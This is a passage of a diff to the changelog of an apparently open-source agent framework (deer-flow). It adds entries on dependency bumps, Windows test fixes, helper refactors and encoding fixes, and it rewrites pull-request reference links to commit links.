+  `_LARK_CLI_RUNTIME_CONTAINER_PATH` literal. ([#7554])
+
+- **provisioner:** Remove the ignored `include_legacy_skills` parameter from
+  `_build_volumes`, `_build_volume_mounts`, and `_build_pod` in
+  `docker/provisioner/app.py`. The request field stays on
+  `CreateSandboxRequest`, accepted and logged so older Gateways keep working,
+  but it no longer gates any mount — the public/custom/legacy skills
+  projections are built unconditionally, which the slimmed PVC tests now assert
+  without passing the flag. ([#7555])
+
+- **gateway:** Remove unused frontend components and an unused helper: the
+  `components/ai-elements/` canvas-flow set (`canvas`, `checkpoint`,
+  `connection`, `context`, `controls`, `edge`, `image`, `node`,
+  `open-in-chat`, `panel`, `plan`, `sources`, `toolbar`, `web-preview`) that
+  nothing imports, which also drops the `@xyflow/react` and `tokenlens`
+  dependencies, and the unused `_group_searchable_datasets` function in the
+  RAGFlow community tools. No user-facing behavior changes. ([#7543])
+
+- **deps:** Bump the transitive `opentelemetry-api` lock entry from 1.41.1 to
+  1.45.1 in `backend/uv.lock`. The new version no longer requires
+  `importlib-metadata` (dropped from the lock along with `zipp`), and the
+  refreshed resolution adds `opentelemetry-exporter-http-transport` and
+  `opentelemetry-exporter-otlp-common` lock entries. ([#7510])
+
+- **sandbox:** Make the `test_bench_sandbox_prewarm` coarse-clock regression
+  deterministic by replacing the benchmark module's clock binding
+  (`bench.time`) with a fixed-tick fake instead of quantizing the real
+  `time.monotonic` and spinning until a fresh bucket starts. `Trace` is now
+  initialized from the controlled clock, asyncio keeps its real clock so
+  timeouts still fire, and the tick advances exactly at the acquire/tool event
+  gate; the old same-tick test becomes a parametrized case over a 0.0 and
+  0.015 tick offset, and `backend/tests/AGENTS.md` records the
+  pattern. ([#7513])
+
+- **deps:** Bump `zod` from 4.3.6 to 4.6.7 in the frontend lockfile. The
+  dependency is indirect, so only `frontend/pnpm-lock.yaml` changes.
+  ([#7512])
+
+- **deps:** Bump `langgraph-checkpoint-postgres` from 3.1.2 to 3.1.3 in the
+  backend lockfile.
+  ([#7511])
+
+- **gateway:** Keep strong references to DingTalk stream message handler
+  tasks and log their failures. The stream loop previously passed each frame
+  to `client.background_task(...)` via a bare `asyncio.create_task(...)`
+  whose result was dropped; asyncio only holds a weak reference until the
+  task is awaited, so a handler could be garbage-collected mid-execution and
+  silently drop a message, and any exception it raised was never observed.
+  Tasks now land in `DingTalkChannel._background_tasks` with a done callback
+  discarding them (the set stays bounded) and `_log_task_error` retrieving
+  and logging exceptions, matching the tracking used by the subagent
+  executor and MCP session pool.
+  ([#7429])
+
+- **scripts:** Pin the `scripts/test-config-version.sh` wrapper's uv index
+  isolation with a new test suite. The wrapper exists so a host whose `uv`
+  points at a mirror that blocks dependencies can still run
+  `tests/test_config_version.py`, but nothing pinned the contract: dropping
+  one of the cleared `UV_INDEX`/`UV_EXTRA_INDEX_URL`/`UV_INDEX_URL` names or
+  the `UV_DEFAULT_INDEX` export would silently restore the failure the
+  wrapper was added for. The new `test_test_config_version_script.py` runs
+  the real script against a stand-in `uv` on `PATH` and asserts the
+  environment the child actually receives, plus that arguments such as
+  `--deselect` are forwarded to the
+  `pytest -q tests/test_config_version.py` invocation.
+  ([#7453])
+
+- **mcp:** Add test coverage showing that waiters on other event loops retry the
+  token refresh after the refresh owner fails, whether the owner dies with a
+  cancellation or a `RuntimeError`. The new `OAuthTokenManager` cases hold
+  the first `post` to the token endpoint across a `ThreadPoolExecutor` of
+  independent `asyncio.run` callers, assert that a pending waiter elects a
+  replacement owner and that all waiters recover with the refreshed token. A
+  dynamic-context blocking-IO test now patches `_read_failures_are_fatal` to
+  false and releases its blocked inject in a `finally` block so the scenario
+  cleans up on assertion failure.
+  ([#7458])
+
+- **deps:** Bump `pillow` from 12.3.0 to 13.0.0 in
+  `tests/skills/requirements.txt`.
+  ([#7443])
+
+- **deps-dev:** Bump `happy-dom` from 20.11.1 to 21.0.4 in the frontend and
+  isolate decorative `FlipDisplay` animations from DOM test suites. Happy
+  DOM 21's animation cancellation rejects `finished`, so the content/state
+  suites for `subtask-card` and `tool-call-details` now swap in a
+  `tests/unit/helpers/flip-display.tsx` stub that keeps children, classes, and
+  keyed remounts via `uniqueKey` without exercising Motion's browser animation
+  lifecycle; real animation behavior stays in Playwright, and rejection
+  reporting stays enabled.
+  ([#7391])
+
+- **lark:** Pin the failure contract of `_publish_bytes_atomically` for Lark
+  CLI downloads with regression tests and documentation. A failed write,
+  fsync, or `os.replace` leaves the previous file intact, and removing the
+  staged temporary is best-effort: when the unlink fails, or even the
+  warning-log handler itself raises, the original publish error (including a
+  `KeyboardInterrupt`) is still the one raised. The tests also record that
+  `mkstemp` publishes mode `0o600` and that callers chmod the final path
+  afterward. The cleanup call itself landed earlier in #7200; this change
+  locks it against regressions.
+  ([#7329])
+
+- **deps:** Bump `next` from 16.3.8 to 16.4.1 in `frontend/package.json` and the
+  lockfile.
+  ([#7384])
+
+- **skill:** Run the root public skill script regression suite (`tests/skills/`)
+  in Skill Review CI, independently of package review. A new `skill-tests` job
+  syncs the backend dev group and runs `pytest` against `tests/skills`, fails
+  instead of silently skipping data-analysis tests when `duckdb`, `openpyxl`,
+  or `requests` are missing, and sets `PYTHONDONTWRITEBYTECODE=1` so test
+  imports do not leave `.pyc` files inside the reviewed skill packages.
+  Changes to `tests/skills/**` now trigger the workflow, and a new
+  `test_skill_script_ci.py` pins that the job keeps collecting every root skill
+  test module and stays gated by the same draft filter as package review.
+  ([#7350])
+
+- **config:** Add a `make test-config-version` target that runs the config
+  upgrade suite (`tests/test_config_version.py`) against public PyPI. On hosts
+  whose `uv` points at a mirror that blocks dependencies, the suite previously
+  failed with no workaround that left the operator's indexes alone;
+  `scripts/test-config-version.sh` unsets `UV_INDEX`, `UV_EXTRA_INDEX_URL`, and
+  the deprecated `UV_INDEX_URL`, exports
+  `UV_DEFAULT_INDEX=https://pypi.org/simple`, and runs
+  `uv run --locked pytest -q tests/test_config_version.py` with any extra
+  arguments forwarded. Normal `uv` and `config-upgrade` invocations keep the
+  host's configured indexes, and `CONTRIBUTING.md` documents the opt-in target.
+  ([#7251])
+
+- **deps:** Bump `oauthlib` from 3.3.1 to 4.0.0 in the backend lockfile. The
+  dependency is indirect, so only `backend/uv.lock` changes.
+  ([#7240])
+
+- **deps:** Bump `certifi` from 2026.4.22 to 2026.10.19 in the backend lockfile,
+  refreshing the bundled CA certificate list.
+  ([#7239])
+
+- **deps:** Bump `pillow` from 12.3.0 to 13.0.0 in the backend lockfile. The
+  dependency is indirect, so only `backend/uv.lock` changes.
+  ([#7238])
+
+- **frontend:** Remove the deprecated, unused `hast` and `@types/gsap`
+  packages. Existing `@types/hast` and GSAP's bundled types continue to supply
+  the required declarations. ([#7108])
+
+- **tests:** Skip POSIX-only skill mutation cases on Windows while retaining
+  portable coverage, and release a pooled SQLite fixture connection before
+  the database-removal test. ([#7154])
+
+- **benchmarks:** Add opt-in OpenSandbox coverage to the standalone sandbox
+  benchmark, using the production provider for cold/warm reuse, replica
+  pressure and idle reaping. Cleanup failures produce failed shutdown evidence
+  instead of a successful benchmark summary. ([#7059])
+
+- **tests:** Pass an allowlist of base Windows system and temporary-directory
+  environment variables to the isolated live-policy pytest child, allowing
+  interpreter initialization while retaining credential isolation. ([#6439])
+
+- **tests:** Repair six Windows-host fixture and assertion failures across
+  command execution, binary reads, Lark file modes, skill review and extension
+  archive checks while preserving the underlying behavior contracts. ([#6787])
+
+- **ci:** Run the unified extension packaging checker on every bundled example
+  when relevant examples, host code, dependencies, checker or workflow changes,
+  exercising the actual wheel and browser assets. ([#6788])
+
+- **mcp:** Expose server-scoped discovery results with fully wrapped tool
+  groups and stdio binding ownership. Preserve the existing ordered flattened
+  public API and distinguish successful zero-tool discovery from failure,
+  providing the prerequisite for selective caching. ([#6734])
+
+- **deps:** Bump `lark-oapi` from 1.5.5 to 1.7.3 in `/backend`. ([#6665])
+
+- **models:** Give reasoning capture a single owner. The byte-identical
+  private copies of `_with_reasoning_content` and `_get_typed_choice_message`
+  in the `patched_mimo` and `patched_stepfun` OpenAI-compatible adapters move
+  to `models/reasoning_capture.py` (`with_reasoning_content`,
+  `typed_choice_message`), so a fix to attach-without-mutating semantics can
+  no longer land in one adapter and leave the other behind; providers whose
+  reasoning handling genuinely differs keep their own code, and a source
+  census test fails if any module restates either function body. ([#6639])
+
+- **community:** Give retrieval credential handling a single owner. The
+  byte-identical copies of the `SecretStr` unwrap, API-key redaction and
+  URL-userinfo refusal in `community/lightrag` and `community/ragflow` move
+  to `community/provider_credentials.py` (`resolve_api_key`,
+  `redact_secret`, `reject_url_userinfo`), so hardening one provider no
+  longer leaves the other silently un-patched; provider policies (LightRAG
+  tolerating a missing key, RAGFlow refusing one) stay per-provider, and a
+  census test fails if any provider package restates the rules. ([#6638])
+
+- **tests:** Route four backend tests that plant fixture symlinks with a
+  bare `Path.symlink_to` through the existing `symlink_or_skip` helper, so
+  stock Windows hosts without Developer Mode skip them instead of erroring
+  with `OSError: [WinError 1314]`. The TOCTOU sandbox-perms test probes
+  symlink creation before installing its `os.lstat` hook and is marked
+  POSIX-only. No runtime code changed. ([#6619])
+
+- **support-bundle:** The launcher dotenv tests pass on Windows hosts.
+  All 30 failures in `backend/tests/test_support_bundle.py` funneled
+  through `_local_launcher_home()`: `shutil.which("bash")` resolved to the
+  WSL launcher in System32 (the last `shutil.which("bash")` in the suite —
+  #5404's `require_script_bash()` stub had migrated every other file, and
+  the stub's UTF-16 output broke the subprocess decode), and even real
+  Git Bash answered in MSYS paths the test could not turn back into
+  Windows directories. The helper now uses `require_script_bash()`,
+  converts the home with `cygpath -w` inside the shell script (routing it
+  through argv lets MSYS rewrite the literal `'${PWD}'` cases), and pins
+  `USERPROFILE` for the unquoted `~/...` fixture, which Git Bash and
+  Python's `expanduser()` resolve from different variables. POSIX hosts
+  are untouched. ([#6544])
+
+- **deps:** Bump `mako` from 1.3.12 to 1.4.2 in `/backend`. ([#6524])
+
+- **deps:** Bump `next` from 16.3.6 to 16.3.8 in `/frontend`. ([#6523])
+
+- **deps:** Bump `langgraph-sdk` from 0.4.2 to 0.4.4 in `/backend`. ([#6514])
+
+- **test:** Remove Windows clock and path assumptions from two backend
+  tests. `test_dotenv_location_tilde_expands_like_source[quoted-config-path]`
+  asserted a POSIX path spelling and now uses the platform-native
+  `str(Path(...))` value;
+  `test_scheduled_cleanup_barrier_keeps_lease_renewal_and_remote_cancel_active`
+  compared two immediate UTC timestamps with a strict `>`, which Windows'
+  coarse clock can tie, and now establishes a confirmed deadline 10 seconds
+  inside the 30-second lease window. ([#6474])
+
+- **blocking-io:** Compare the blocking-I/O detector's emitted path
+  portably. The JSON schema test asserted the emitted `location.path`
+  against `str(source_file)`, but `scan_file` builds that field through
+  `relative_to_repo`, which returns `.as_posix()` on both branches — on
+  Windows `str()` yields backslashes, so the test failed there and the CI,
+  which runs on Linux, could not see it. The assertion now uses
+  `source_file.as_posix()`; a no-op on Linux, with the detector, its
+  emitted schema and every other test unchanged. ([#6427])
+
+- **deps:** Bump `urllib3` from 2.7.0 to 2.8.0 in `/backend`. ([#6404])
+
+- **deps:** Bump `pyjwt` from 2.13.0 to 2.15.0 in `/backend`. ([#6403])
+
+- **deps:** Bump `next` from 16.3.3 to 16.3.6 in `/frontend`. ([#6402])
+
+- **tests:** Skip the MAX_PATH-exceeding blocking-io anchors on Windows.
+  Twelve anchors under `backend/tests/blocking_io/` failed deterministically
+  with `OSError: [Errno 206] Filename or extension too long` because the
+  document layout they exercise on disk
+  (`users/<uid>/projects/<hash>/documents/<xx>/<sha256>/<id>/original`)
+  pushes past the 260-character Windows limit under a pytest `tmp_path`
+  prefix. A shared module-level `pytest.mark.skipif(os.name == "nt", ...)`
+  marker is applied to the three affected files, matching the host-bound
+  anchor convention already merged; the anchors keep running on POSIX and
+  the markers are no-ops there. No production code changes. ([#6361])
 
 - **persistence:** Add historical regression coverage for the run-change clock repair
   and its rollback. Databases created from the published migration graph at
@@ -4452,17 +14662,21 @@ This release closes that milestone with **439 merged pull requests**.
   writes, and verify healthy positions survive repeated bootstrap, downgrade, and
   re-upgrade. Documentation only — the repair itself landed in #5517; no runtime
   behavior change. ([#5518])
+
 - **capabilities:** Internal cleanup of the capability gallery and MCP
   connection validation: named status/action helpers with early returns, a
   separate `validate_mcp_connection()` with unchanged 422 responses, a shared
   `installationQuery()`, and removal of an unused display-name argument from
   `catalogForServer()`. Rendered UI and behavior are unchanged. ([#5580])
+
 - **deps:** Bump `anyio` from 4.13.0 to 4.14.2 in `/backend`. ([#5583])
+
 - **sandbox:** Share offline search contracts across sandbox providers. A new
   112-case parameterized suite exercises the same `ls` / `glob` / `grep`
   scenarios through all six adapters against a shared fixture filesystem,
   covering ignored descendants, special paths, grep scope, overflow, transport
   failures, and unavailable binaries. Production code is unchanged. ([#5677])
+
 - **persistence:** `langgraph-checkpoint` is bumped to `>=4.2.0,<5.0` and the
   postgres extra's `langgraph-checkpoint-postgres` to `>=3.1.2,<3.2`, letting
   `checkpoint_patches.py` drop its `InMemorySaver` patch in favor of the
@@ -4471,6 +14685,7 @@ This release closes that milestone with **439 merged pull requests**.
   them a resolver can quietly install the versions whose bug is no longer
   patched. Behavior is unchanged — the local patch had been masking the bug.
   ([#5734])
+
 - **tests:** Cover the delta-history cache's full-to-delta migration and pin
   two open upstream `DeltaChannel` defects. The migration contract now runs
   with the history cache disabled, cold, and warm, asserting materialized
@@ -4568,6 +14783,15 @@ This release closes that milestone with **439 merged pull requests**.
   coverage stays excluded. A new test pins the concurrent startup and the
   wait-for-every-shard failure reporting with offline worker doubles.
   ([#6324])
+
+- **integrations:** Lark/Feishu CLI output is decoded as UTF-8 instead of with
+  the host locale. `lark-cli` (a native binary shipped through the
+  `@larksuite/cli` npm package) and npm both write UTF-8 to a pipe, but every
+  capture in `lark_cli.py` passed `text=True` without an `encoding`, so a host
+  whose ANSI code page is not UTF-8 (cp936, cp1252) silently mangled non-ASCII
+  fields — `auth status --json` returned a garbled `userName`, and an
+  undecodable byte could kill the reader thread and leave `stdout` as `None`,
+  reporting a healthy CLI as unavailable. ([#6590])
 
 ## [2.1.0] — 2026-09-24
 
@@ -8228,8 +18452,8 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#3810]: https://github.com/bytedance/deer-flow/pull/3810
 [#3812]: https://github.com/bytedance/deer-flow/pull/3812
 [#3821]: https://github.com/bytedance/deer-flow/pull/3821
-[#3823]: https://github.com/bytedance/deer-flow/pull/3823
-[#3824]: https://github.com/bytedance/deer-flow/pull/3824
+[#3823]: https://github.com/bytedance/deer-flow/commit/a0d9744d5af14c520efdb45a2988691d59ef246e
+[#3824]: https://github.com/bytedance/deer-flow/commit/904cee4a7248dcd3e57de9b56677bb1386e0fcbb
 [#3826]: https://github.com/bytedance/deer-flow/pull/3826
 [#3828]: https://github.com/bytedance/deer-flow/pull/3828
 [#3833]: https://github.com/bytedance/deer-flow/pull/3833
@@ -8652,11 +18876,11 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#4817]: https://github.com/bytedance/deer-flow/pull/4817
 [#4820]: https://github.com/bytedance/deer-flow/pull/4820
 [#4822]: https://github.com/bytedance/deer-flow/pull/4822
-[#4823]: https://github.com/bytedance/deer-flow/pull/4823
-[#4825]: https://github.com/bytedance/deer-flow/pull/4825
+[#4823]: https://github.com/bytedance/deer-flow/commit/3a967d4f9abee1272c1b3f142310120367c38fb3
+[#4825]: https://github.com/bytedance/deer-flow/commit/9668b35b1a66e22358b2447e3de256d9138ad5ad
 [#4826]: https://github.com/bytedance/deer-flow/pull/4826
 [#4827]: https://github.com/bytedance/deer-flow/pull/4827
-[#4830]: https://github.com/bytedance/deer-flow/pull/4830
+[#4830]: https://github.com/bytedance/deer-flow/commit/adf6c422c2aa2aa023d6534369999981594f12e3
 [#4833]: https://github.com/bytedance/deer-flow/pull/4833
 [#4834]: https://github.com/bytedance/deer-flow/pull/4834
 [#4836]: https://github.com/bytedance/deer-flow/pull/4836
@@ -8691,7 +18915,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#4918]: https://github.com/bytedance/deer-flow/pull/4918
 [#4919]: https://github.com/bytedance/deer-flow/pull/4919
 [#4921]: https://github.com/bytedance/deer-flow/pull/4921
-[#4928]: https://github.com/bytedance/deer-flow/pull/4928
+[#4928]: https://github.com/bytedance/deer-flow/commit/f1f4af99bbf1cffb83a80744bf6e4a44ee8f24be
 [#4929]: https://github.com/bytedance/deer-flow/pull/4929
 [#4933]: https://github.com/bytedance/deer-flow/pull/4933
 [#4936]: https://github.com/bytedance/deer-flow/pull/4936
@@ -8741,7 +18965,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5039]: https://github.com/bytedance/deer-flow/pull/5039
 [#5041]: https://github.com/bytedance/deer-flow/pull/5041
 [#5045]: https://github.com/bytedance/deer-flow/pull/5045
-[#5047]: https://github.com/bytedance/deer-flow/pull/5047
+[#5047]: https://github.com/bytedance/deer-flow/commit/c6f6a01f56b04b6c99d73df82ed6053beb8c1a10
 [#5049]: https://github.com/bytedance/deer-flow/pull/5049
 [#5050]: https://github.com/bytedance/deer-flow/pull/5050
 [#5051]: https://github.com/bytedance/deer-flow/pull/5051
@@ -8810,7 +19034,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5217]: https://github.com/bytedance/deer-flow/pull/5217
 [#5219]: https://github.com/bytedance/deer-flow/pull/5219
 [#5221]: https://github.com/bytedance/deer-flow/pull/5221
-[#5224]: https://github.com/bytedance/deer-flow/pull/5224
+[#5224]: https://github.com/bytedance/deer-flow/commit/572744975d369fda88168aaa7b481282f939affe
 [#5225]: https://github.com/bytedance/deer-flow/pull/5225
 [#5227]: https://github.com/bytedance/deer-flow/pull/5227
 [#5228]: https://github.com/bytedance/deer-flow/pull/5228
@@ -8819,9 +19043,9 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5236]: https://github.com/bytedance/deer-flow/pull/5236
 [#5238]: https://github.com/bytedance/deer-flow/pull/5238
 [#5239]: https://github.com/bytedance/deer-flow/pull/5239
-[#5244]: https://github.com/bytedance/deer-flow/pull/5244
+[#5244]: https://github.com/bytedance/deer-flow/commit/9ce6fdcb2252ea005b4fa98ca50bd3857e1f681a
 [#5245]: https://github.com/bytedance/deer-flow/pull/5245
-[#5247]: https://github.com/bytedance/deer-flow/pull/5247
+[#5247]: https://github.com/bytedance/deer-flow/commit/fa89a125267be4213009376ec0e232a0c2411ca8
 [#5249]: https://github.com/bytedance/deer-flow/pull/5249
 [#5251]: https://github.com/bytedance/deer-flow/pull/5251
 [#5254]: https://github.com/bytedance/deer-flow/pull/5254
@@ -8878,7 +19102,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5367]: https://github.com/bytedance/deer-flow/pull/5367
 [#5369]: https://github.com/bytedance/deer-flow/pull/5369
 [#5371]: https://github.com/bytedance/deer-flow/pull/5371
-[#5373]: https://github.com/bytedance/deer-flow/pull/5373
+[#5373]: https://github.com/bytedance/deer-flow/commit/d5ae3882b6708fa9af7289a0c3c0be3eee157203
 [#5374]: https://github.com/bytedance/deer-flow/pull/5374
 [#5375]: https://github.com/bytedance/deer-flow/pull/5375
 [#5377]: https://github.com/bytedance/deer-flow/pull/5377
@@ -8905,7 +19129,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5408]: https://github.com/bytedance/deer-flow/pull/5408
 [#5410]: https://github.com/bytedance/deer-flow/pull/5410
 [#5411]: https://github.com/bytedance/deer-flow/pull/5411
-[#5413]: https://github.com/bytedance/deer-flow/pull/5413
+[#5413]: https://github.com/bytedance/deer-flow/commit/daf32cd24632f2cc7465aeb62f2a1e1e768eceb2
 [#5415]: https://github.com/bytedance/deer-flow/pull/5415
 [#5416]: https://github.com/bytedance/deer-flow/pull/5416
 [#5418]: https://github.com/bytedance/deer-flow/pull/5418
@@ -9043,6 +19267,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5634]: https://github.com/bytedance/deer-flow/pull/5634
 [#5640]: https://github.com/bytedance/deer-flow/pull/5640
 [#5643]: https://github.com/bytedance/deer-flow/pull/5643
+[#5645]: https://github.com/bytedance/deer-flow/pull/5645
 [#5647]: https://github.com/bytedance/deer-flow/pull/5647
 [#5648]: https://github.com/bytedance/deer-flow/pull/5648
 [#5649]: https://github.com/bytedance/deer-flow/pull/5649
@@ -9087,8 +19312,8 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5736]: https://github.com/bytedance/deer-flow/pull/5736
 [#5738]: https://github.com/bytedance/deer-flow/pull/5738
 [#5739]: https://github.com/bytedance/deer-flow/pull/5739
-[#5740]: https://github.com/bytedance/deer-flow/pull/5740
-[#5741]: https://github.com/bytedance/deer-flow/pull/5741
+[#5740]: https://github.com/bytedance/deer-flow/commit/e7128dc7d6b4d49153b10f7276f010384ec4e6af
+[#5741]: https://github.com/bytedance/deer-flow/commit/363b0fc1b4a5bd6c142d1f1df9fb9743cca550a3
 [#5745]: https://github.com/bytedance/deer-flow/pull/5745
 [#5748]: https://github.com/bytedance/deer-flow/pull/5748
 [#5750]: https://github.com/bytedance/deer-flow/pull/5750
@@ -9101,7 +19326,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5760]: https://github.com/bytedance/deer-flow/pull/5760
 [#5761]: https://github.com/bytedance/deer-flow/pull/5761
 [#5762]: https://github.com/bytedance/deer-flow/pull/5762
-[#5763]: https://github.com/bytedance/deer-flow/pull/5763
+[#5763]: https://github.com/bytedance/deer-flow/commit/39351315bf5d096fc84ad8307d3702b6aa5b3e24
 [#5767]: https://github.com/bytedance/deer-flow/pull/5767
 [#5769]: https://github.com/bytedance/deer-flow/pull/5769
 [#5775]: https://github.com/bytedance/deer-flow/pull/5775
@@ -9126,6 +19351,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5804]: https://github.com/bytedance/deer-flow/pull/5804
 [#5806]: https://github.com/bytedance/deer-flow/pull/5806
 [#5807]: https://github.com/bytedance/deer-flow/pull/5807
+[#5808]: https://github.com/bytedance/deer-flow/pull/5808
 [#5811]: https://github.com/bytedance/deer-flow/pull/5811
 [#5812]: https://github.com/bytedance/deer-flow/pull/5812
 [#5815]: https://github.com/bytedance/deer-flow/pull/5815
@@ -9163,10 +19389,12 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5870]: https://github.com/bytedance/deer-flow/pull/5870
 [#5872]: https://github.com/bytedance/deer-flow/pull/5872
 [#5875]: https://github.com/bytedance/deer-flow/pull/5875
+[#5876]: https://github.com/bytedance/deer-flow/pull/5876
 [#5879]: https://github.com/bytedance/deer-flow/pull/5879
+[#5880]: https://github.com/bytedance/deer-flow/pull/5880
 [#5881]: https://github.com/bytedance/deer-flow/pull/5881
 [#5883]: https://github.com/bytedance/deer-flow/pull/5883
-[#5884]: https://github.com/bytedance/deer-flow/pull/5884
+[#5884]: https://github.com/bytedance/deer-flow/commit/e8cb5e9c4f5f274401eeb555aff62e713035cbf4
 [#5888]: https://github.com/bytedance/deer-flow/pull/5888
 [#5890]: https://github.com/bytedance/deer-flow/pull/5890
 [#5892]: https://github.com/bytedance/deer-flow/pull/5892
@@ -9212,6 +19440,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5965]: https://github.com/bytedance/deer-flow/pull/5965
 [#5966]: https://github.com/bytedance/deer-flow/pull/5966
 [#5968]: https://github.com/bytedance/deer-flow/pull/5968
+[#5973]: https://github.com/bytedance/deer-flow/issues/5973
 [#5977]: https://github.com/bytedance/deer-flow/pull/5977
 [#5978]: https://github.com/bytedance/deer-flow/pull/5978
 [#5980]: https://github.com/bytedance/deer-flow/pull/5980
@@ -9219,20 +19448,24 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#5982]: https://github.com/bytedance/deer-flow/pull/5982
 [#5983]: https://github.com/bytedance/deer-flow/pull/5983
 [#5987]: https://github.com/bytedance/deer-flow/pull/5987
+[#5988]: https://github.com/bytedance/deer-flow/pull/5988
 [#5990]: https://github.com/bytedance/deer-flow/pull/5990
 [#5991]: https://github.com/bytedance/deer-flow/pull/5991
 [#5994]: https://github.com/bytedance/deer-flow/pull/5994
 [#5998]: https://github.com/bytedance/deer-flow/pull/5998
 [#5999]: https://github.com/bytedance/deer-flow/pull/5999
-[#6009]: https://github.com/bytedance/deer-flow/pull/6009
+[#6000]: https://github.com/bytedance/deer-flow/pull/6000
+[#6008]: https://github.com/bytedance/deer-flow/pull/6008
+[#6009]: https://github.com/bytedance/deer-flow/commit/b87ebd940227465d611084e5bf49582aaeb4e9bd
 [#6013]: https://github.com/bytedance/deer-flow/pull/6013
-[#6015]: https://github.com/bytedance/deer-flow/pull/6015
+[#6015]: https://github.com/bytedance/deer-flow/commit/f87a04e581829ff35afd4fa228240071b486192f
 [#6017]: https://github.com/bytedance/deer-flow/pull/6017
 [#6018]: https://github.com/bytedance/deer-flow/pull/6018
 [#6020]: https://github.com/bytedance/deer-flow/pull/6020
 [#6023]: https://github.com/bytedance/deer-flow/pull/6023
 [#6024]: https://github.com/bytedance/deer-flow/pull/6024
 [#6026]: https://github.com/bytedance/deer-flow/pull/6026
+[#6030]: https://github.com/bytedance/deer-flow/pull/6030
 [#6034]: https://github.com/bytedance/deer-flow/pull/6034
 [#6036]: https://github.com/bytedance/deer-flow/pull/6036
 [#6040]: https://github.com/bytedance/deer-flow/pull/6040
@@ -9240,20 +19473,24 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#6045]: https://github.com/bytedance/deer-flow/pull/6045
 [#6046]: https://github.com/bytedance/deer-flow/pull/6046
 [#6048]: https://github.com/bytedance/deer-flow/pull/6048
+[#6051]: https://github.com/bytedance/deer-flow/pull/6051
 [#6054]: https://github.com/bytedance/deer-flow/pull/6054
 [#6056]: https://github.com/bytedance/deer-flow/pull/6056
 [#6057]: https://github.com/bytedance/deer-flow/pull/6057
 [#6058]: https://github.com/bytedance/deer-flow/pull/6058
 [#6059]: https://github.com/bytedance/deer-flow/pull/6059
+[#6060]: https://github.com/bytedance/deer-flow/pull/6060
 [#6062]: https://github.com/bytedance/deer-flow/pull/6062
 [#6063]: https://github.com/bytedance/deer-flow/pull/6063
-[#6066]: https://github.com/bytedance/deer-flow/pull/6066
+[#6066]: https://github.com/bytedance/deer-flow/commit/73fdbcfdf4b5f4037b62bc2ce9d8b60ec04e69f8
 [#6067]: https://github.com/bytedance/deer-flow/pull/6067
 [#6068]: https://github.com/bytedance/deer-flow/pull/6068
 [#6069]: https://github.com/bytedance/deer-flow/pull/6069
 [#6070]: https://github.com/bytedance/deer-flow/pull/6070
+[#6071]: https://github.com/bytedance/deer-flow/pull/6071
 [#6073]: https://github.com/bytedance/deer-flow/pull/6073
 [#6074]: https://github.com/bytedance/deer-flow/pull/6074
+[#6075]: https://github.com/bytedance/deer-flow/pull/6075
 [#6076]: https://github.com/bytedance/deer-flow/pull/6076
 [#6078]: https://github.com/bytedance/deer-flow/pull/6078
 [#6081]: https://github.com/bytedance/deer-flow/pull/6081
@@ -9269,16 +19506,19 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#6102]: https://github.com/bytedance/deer-flow/pull/6102
 [#6103]: https://github.com/bytedance/deer-flow/pull/6103
 [#6105]: https://github.com/bytedance/deer-flow/pull/6105
+[#6107]: https://github.com/bytedance/deer-flow/pull/6107
 [#6109]: https://github.com/bytedance/deer-flow/pull/6109
-[#6112]: https://github.com/bytedance/deer-flow/pull/6112
+[#6112]: https://github.com/bytedance/deer-flow/commit/52b21d13ac6e674a19cb76013d097e73f108c994
 [#6113]: https://github.com/bytedance/deer-flow/pull/6113
 [#6115]: https://github.com/bytedance/deer-flow/pull/6115
 [#6117]: https://github.com/bytedance/deer-flow/pull/6117
 [#6122]: https://github.com/bytedance/deer-flow/pull/6122
 [#6126]: https://github.com/bytedance/deer-flow/pull/6126
+[#6127]: https://github.com/bytedance/deer-flow/pull/6127
 [#6128]: https://github.com/bytedance/deer-flow/pull/6128
 [#6130]: https://github.com/bytedance/deer-flow/pull/6130
 [#6132]: https://github.com/bytedance/deer-flow/pull/6132
+[#6133]: https://github.com/bytedance/deer-flow/pull/6133
 [#6134]: https://github.com/bytedance/deer-flow/pull/6134
 [#6135]: https://github.com/bytedance/deer-flow/pull/6135
 [#6136]: https://github.com/bytedance/deer-flow/pull/6136
@@ -9290,6 +19530,7 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#6150]: https://github.com/bytedance/deer-flow/pull/6150
 [#6151]: https://github.com/bytedance/deer-flow/pull/6151
 [#6152]: https://github.com/bytedance/deer-flow/pull/6152
+[#6153]: https://github.com/bytedance/deer-flow/pull/6153
 [#6154]: https://github.com/bytedance/deer-flow/pull/6154
 [#6155]: https://github.com/bytedance/deer-flow/pull/6155
 [#6158]: https://github.com/bytedance/deer-flow/pull/6158
@@ -9367,8 +19608,9 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
 [#6297]: https://github.com/bytedance/deer-flow/pull/6297
 [#6298]: https://github.com/bytedance/deer-flow/pull/6298
 [#6299]: https://github.com/bytedance/deer-flow/pull/6299
+[#6301]: https://github.com/bytedance/deer-flow/pull/6301
 [#6302]: https://github.com/bytedance/deer-flow/pull/6302
-[#6304]: https://github.com/bytedance/deer-flow/pull/6304
+[#6304]: https://github.com/bytedance/deer-flow/commit/b85e4ae74bb407e1e2396243a8a6e8f5b2420e3f
 [#6305]: https://github.com/bytedance/deer-flow/pull/6305
 [#6306]: https://github.com/bytedance/deer-flow/pull/6306
 [#6307]: https://github.com/bytedance/deer-flow/pull/6307
@@ -9387,44 +19629,1147 @@ with **180 merged pull requests** since the first 2.0 milestone tag.
